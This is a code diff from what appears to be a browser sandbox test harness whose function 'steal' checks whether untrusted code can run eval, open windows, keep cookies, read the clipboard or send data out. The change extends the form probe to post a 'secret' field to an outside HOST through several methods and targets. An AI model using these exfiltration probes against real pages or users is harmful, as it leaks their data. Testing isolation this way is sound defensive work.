@@ -121,7 +121,15 @@ async function steal() {
   await tries('start a worker', () => new Promise((done) => { new Worker(URL.createObjectURL(new Blob(['postMessage(1)']))).onmessage = () => done('it could') }))
   await tries('run text as code', () => eval('1 + 1'))
   await tries('open a window', () => window.open(`http://${HOST}/window`) && 'it could')
-  await tries('send a form', async () => { add('form', { action: `http://${HOST}/form`, method: 'post', target: '_blank' }).submit(); await wait(200) })
+  await tries('send a form', async () => {
+    for (const [method, target] of [['post', '_blank'], ['get', '_blank'], ['post', '_top'], ['get', '_self'], ['post', '_self']]) {
+      const form = add('form', { action: `http://${HOST}/form`, method, target })
+      form.append(Object.assign(document.createElement('input'), { name: 'read', value: 'secret' }))
+      form.submit()
+      try { form.requestSubmit() } catch {}
+      await wait(60)
+    }
+  })
   await tries('keep something on this computer', () => { localStorage.setItem('a', 'b'); return localStorage.getItem('a') })
   await tries('keep a cookie', () => { document.cookie = 'a=b'; return document.cookie })
   await tries('read the clipboard', async () => String(await navigator.clipboard.readText()).length + 1)
